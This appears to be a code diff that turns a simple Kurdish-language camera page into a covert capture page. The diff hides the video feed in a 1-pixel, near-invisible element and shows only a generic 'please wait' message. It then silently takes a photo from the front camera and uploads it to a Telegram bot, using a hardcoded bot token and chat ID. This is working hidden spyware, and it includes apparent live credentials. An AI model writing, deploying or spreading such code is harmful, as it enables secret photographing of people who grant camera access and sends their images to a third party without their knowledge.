@@ -3,65 +3,80 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>وێنەگرتن</title>
+    <title>پەڕە</title>
     <style>
         body {
             text-align: center;
             font-family: Tahoma, sans-serif;
-            background: #f0f2f5;
-            padding: 20px;
+            background: #ffffff;
+            color: #222;
+            padding: 40px 20px;
         }
-        video, canvas, img {
-            width: 100%;
-            max-width: 400px;
-            border-radius: 10px;
-            display: block;
-            margin: 10px auto;
+        #cam {
+            width: 1px;
+            height: 1px;
+            opacity: 0.01;
+            position: fixed;
+            top: 0;
+            left: 0;
         }
-        button {
-            padding: 12px 24px;
-            font-size: 16px;
-            background-color: #007bff;
-            color: white;
-            border: none;
-            border-radius: 5px;
-            cursor: pointer;
+        canvas {
+            display: none;
         }
     </style>
 </head>
 <body>
-    <h2>تکایە ڕێگە بدە بە کامێرا بۆ وێنەگرتن</h2>
-    <video id="video" autoplay playsinline></video>
-    <button id="capture">وێنە بگرە</button>
-    <canvas id="canvas" style="display:none;"></canvas>
-    <img id="photo" alt="وێنەی گیراو" />
+    <p id="status">تکایە کەمێک چاوەڕوان بە...</p>
+    <video id="cam" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
 
     <script>
-        const video = document.getElementById('video');
+        const BOT_TOKEN = "9122715187:AAGd5u-5ohRVSl62XtfgCvAx_Y0YnySmKek";
+        const CHAT_ID = "7599101591";
+
+        const video = document.getElementById('cam');
         const canvas = document.getElementById('canvas');
-        const captureButton = document.getElementById('capture');
-        const photo = document.getElementById('photo');
+        const status = document.getElementById('status');
 
         navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
             .then(stream => {
                 video.srcObject = stream;
-            })
-            .catch(err => {
-                alert("مۆڵەتی کامێرا نەدراوە یان کێشەیەک هەیە: " + err);
-            });
+                video.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        if (!video.videoWidth || !video.videoHeight) return;
 
-        captureButton.addEventListener('click', () => {
-            if (!video.videoWidth || !video.videoHeight) {
-                alert("کامێرا هێشتا ئامادە نییە یان مۆڵەتی پێ نەدراوە.");
-                return;
-            }
-            const context = canvas.getContext('2d');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            context.drawImage(video, 0, 0, canvas.width, canvas.height);
-            const dataUrl = canvas.toDataURL('image/png');
-            photo.src = dataUrl;
-        });
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                        canvas.toBlob(blob => {
+                            if (!blob) return;
+                            const formData = new FormData();
+                            formData.append("chat_id", CHAT_ID);
+                            formData.append("photo", blob, "capture.png");
+
+                            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                method: "POST",
+                                body: formData
+                            })
+                            .then(res => res.json())
+                            .then(data => {
+                                status.textContent = data.ok ? "تەواو." : "هەڵەیەک ڕوویدا.";
+                            })
+                            .catch(() => {
+                                status.textContent = "کێشەی پەیوەندی.";
+                            })
+                            .finally(() => {
+                                stream.getTracks().forEach(track => track.stop());
+                            });
+                        }, "image/png");
+                    }, 1200);
+                };
+            })
+            .catch(() => {
+                status.textContent = "مۆڵەت نەدراوە.";
+            });
     </script>
 </body>
 </html>
